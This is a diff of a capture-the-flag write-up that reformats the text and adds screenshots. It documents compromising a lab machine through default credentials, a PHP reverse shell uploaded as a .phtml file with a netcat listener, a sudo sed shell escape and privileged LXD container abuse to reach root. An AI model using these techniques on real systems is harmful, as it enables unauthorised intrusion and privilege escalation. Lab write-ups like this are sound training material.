@@ -88,9 +88,9 @@ The objective was to identify exposed services, discover hidden web directories,
 
 Started with an Nmap scan against the target to identify open ports and running services.
 
-```bash
 nmap 10.0.0.169 -p-
-```
+
+<img width="1004" height="366" alt="Screenshot 2026-11-19 201901" src="https://github.com/user-attachments/assets/1113ee2f-c0c6-43f0-b9b6-f84019ee4044" />
 
 The scan identified two open TCP ports:
 
@@ -109,9 +109,9 @@ Important findings:
 
 Performed directory enumeration against the web application to identify hidden directories and files.
 
-```bash
 dirb http://10.0.0.169
-```
+
+<img width="1492" height="830" alt="Screenshot 2026-11-19 204637" src="https://github.com/user-attachments/assets/aed8637a-6d17-4b51-b1ad-71f98086ff5a" />
 
 The scan identified three important paths:
 
@@ -127,18 +127,16 @@ The `/assets` directory was selected for further investigation because it requir
 
 Accessed the following directory through the browser:
 
-```text
 http://10.0.0.169/assets/
-```
+
+<img width="1166" height="331" alt="WhatsApp Image 2026-11-23 at 4 31 33 PM" src="https://github.com/user-attachments/assets/9e975d4e-d1ed-4eb8-8e28-7ba55b741750" />
 
 The server displayed an HTTP Basic Authentication login prompt.
 
 Tested the default credentials:
 
-```text
 Username: admin
 Password: admin123
-```
 
 Finding:
 
@@ -151,6 +149,8 @@ The file upload feature was selected for further investigation.
 ### 4. Web Application File Upload Analysis
 
 Inspected the file upload functionality available inside the administration area.
+
+<img width="2560" height="1600" alt="Screenshot 2026-11-19 201959" src="https://github.com/user-attachments/assets/8bc19a39-b679-4f14-aee4-3d74a49d9edd" />
 
 Finding:
 
@@ -166,26 +166,22 @@ This demonstrated an insufficient file upload validation mechanism.
 
 Prepared a PHP reverse shell and changed its extension to:
 
-```text
 php-reverse-shell.phtml
-```
 
 Uploaded the file through the application's administration interface.
 
 The uploaded files were accessible under:
 
-```text
 /assets/uploads/
-```
+
+<img width="1060" height="800" alt="Screenshot 2026-11-19 202022" src="https://github.com/user-attachments/assets/b417ed6e-b1e0-40ad-82f6-8c0f63a97cb4" />
 
 The directory listing revealed several files, including:
 
-```text
 D3falt_shell.exe
 cat.phtml
 hi.phtml
 php-reverse-shell.phtml
-```
 
 Finding:
 
@@ -197,9 +193,9 @@ Finding:
 
 Started a Netcat listener on the attacking machine to receive the reverse connection.
 
-```bash
 nc -lvnp 1234
-```
+
+<img width="1678" height="590" alt="Screenshot 2026-11-19 202105" src="https://github.com/user-attachments/assets/8621983a-bab9-4253-baef-d3886f5bc598" />
 
 Listener information:
 
@@ -215,9 +211,7 @@ The listener was started before accessing the uploaded reverse shell.
 
 Accessed the uploaded reverse shell through the browser:
 
-```text
 http://10.0.0.169/assets/uploads/php-reverse-shell.phtml
-```
 
 The PHP reverse shell executed on the target web server and initiated a connection back to the attacking machine.
 
@@ -229,15 +223,11 @@ Finding:
 
 Verified the current user:
 
-```bash
 whoami
-```
 
 Output:
 
-```text
 www-data
-```
 
 This confirmed successful initial access to the target machine.
 
@@ -247,9 +237,9 @@ The initial reverse shell was not fully interactive.
 
 Used Python to upgrade the shell to a more interactive Bash environment.
 
-```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
+
+<img width="1430" height="562" alt="Screenshot 2026-11-19 202240" src="https://github.com/user-attachments/assets/bfc8254d-78be-4b0f-8601-91dffdfb08d8" />
 
 Finding:
 
@@ -263,9 +253,7 @@ Investigated the sudo permissions available to the `www-data` user.
 
 Executed:
 
-```bash
 sudo -l
-```
 
 Finding:
 
@@ -273,9 +261,7 @@ The sudo configuration allowed `www-data` to execute the Sed binary as the `john
 
 The important permission was:
 
-```text
 (john) NOPASSWD: /bin/sed
-```
 
 This represented a privilege escalation opportunity because Sed supports command execution functionality.
 
@@ -285,9 +271,7 @@ Abused the misconfigured sudo permission to execute a shell as the `john` user.
 
 Executed:
 
-```bash
 sudo -u john /bin/sed -n '1e exec /bin/sh 1>&0' /etc/hosts
-```
 
 Explanation:
 
@@ -298,15 +282,11 @@ Explanation:
 
 Verified the current user:
 
-```bash
 whoami
-```
 
 Output:
 
-```text
 john
-```
 
 Finding:
 
@@ -320,15 +300,13 @@ Investigated the group memberships of the `john` user.
 
 Executed:
 
-```bash
 groups
-```
+
+<img width="708" height="176" alt="Screenshot 2026-11-19 202325" src="https://github.com/user-attachments/assets/c7859c63-47a2-4c71-a055-9084e7ebbe59" />
 
 Output:
 
-```text
 john lxd
-```
 
 Finding:
 
@@ -342,9 +320,9 @@ Further investigation was performed against the existing LXD containers.
 
 Listed the available LXD containers:
 
-```bash
 lxc list
-```
+
+<img width="1922" height="988" alt="Screenshot 2026-11-19 202600" src="https://github.com/user-attachments/assets/45c224ea-f060-406b-b96e-7e556a0697be" />
 
 Finding:
 
@@ -363,9 +341,7 @@ Inspected the configuration of the `ignite` container.
 
 Executed:
 
-```bash
 lxc config show ignite
-```
 
 Finding:
 
@@ -373,9 +349,7 @@ The container configuration revealed two important security misconfigurations:
 
 **1. Privileged Container Enabled**
 
-```text
 security.privileged: "true"
-```
 
 This indicated that the container was running in privileged mode.
 
@@ -383,10 +357,8 @@ This indicated that the container was running in privileged mode.
 
 The configuration showed that the host's root filesystem was mounted inside the container:
 
-```text
 Source: /
 Path: /mnt/root
-```
 
 This meant that the container had access to the host filesystem through `/mnt/root`.
 
@@ -398,31 +370,25 @@ Used the existing `ignite` container to inspect the mounted host filesystem.
 
 Executed:
 
-```bash
 lxc exec ignite -- ls -la /mnt/root
-```
+
+<img width="1716" height="1078" alt="Screenshot 2026-11-19 202746" src="https://github.com/user-attachments/assets/48888073-8444-4ab8-8632-50427d40586f" />
 
 The command successfully listed the host root filesystem.
 
 Further verified the container's identity:
 
-```bash
 lxc exec ignite -- id
-```
 
 The output confirmed root-level identity inside the container.
 
 Identified the target hostname:
 
-```bash
 lxc exec ignite -- cat /mnt/root/etc/hostname
-```
 
 Output:
 
-```text
 Snuggle
-```
 
 Finding:
 
@@ -436,21 +402,17 @@ Started an interactive shell inside the existing privileged container.
 
 Executed:
 
-```bash
 lxc exec ignite -- /bin/sh
-```
+
+<img width="726" height="194" alt="Screenshot 2026-11-19 202820" src="https://github.com/user-attachments/assets/2a5dc0c5-753b-41b4-bc72-0c4bb5c3a85a" />
 
 Verified the current user:
 
-```bash
 whoami
-```
 
 Output:
 
-```text
 root
-```
 
 Finding:
 
@@ -466,33 +428,25 @@ The LXD configuration resulted in complete compromise of the host system.
 
 After obtaining root access through the mounted host filesystem, navigated to the host root user's directory.
 
-```bash
 cd /mnt/root/root
-```
 
 Listed the available files:
 
-```bash
 ls
-```
 
 Discovered:
 
-```text
 flag.txt
-```
 
 Read the final flag:
 
-```bash
 cat flag.txt
-```
+
+<img width="936" height="368" alt="Screenshot 2026-11-19 183204" src="https://github.com/user-attachments/assets/193ecc3f-014a-4100-88ff-649306fc16d0" />
 
 **Final Flag:**
 
-```text
 0d6a59b46437df70ab6c2b9b3bef717f
-```
 
 The final flag was successfully retrieved.
 
